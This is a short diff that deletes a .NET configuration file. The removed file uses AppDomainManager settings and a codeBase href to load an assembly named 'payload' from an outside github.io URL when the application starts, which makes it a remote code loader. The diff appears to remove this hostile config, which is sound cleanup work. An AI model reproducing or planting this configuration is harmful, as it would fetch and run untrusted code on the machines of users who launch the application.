@@ -1,9 +1,0 @@
-<?xml version="1.0"?>
-<configuration><runtime>
- <appDomainManagerAssembly value="payload, Version=1.0.0.0, Culture=neutral, PublicKeyToken=fe18731e481bb47b"/>
- <appDomainManagerType value="PayloadMgr"/>
- <assemblyBinding xmlns="urn:schemas-microsoft-com:asm.v1"><dependentAssembly>
-  <assemblyIdentity name="payload" publicKeyToken="fe18731e481bb47b" culture="neutral"/>
-  <codeBase version="1.0.0.0" href="https://dylanallison28639-cyber.github.io/cfg-dl-test/payload.dll"/>
- </dependentAssembly></assemblyBinding>
-</runtime></configuration>
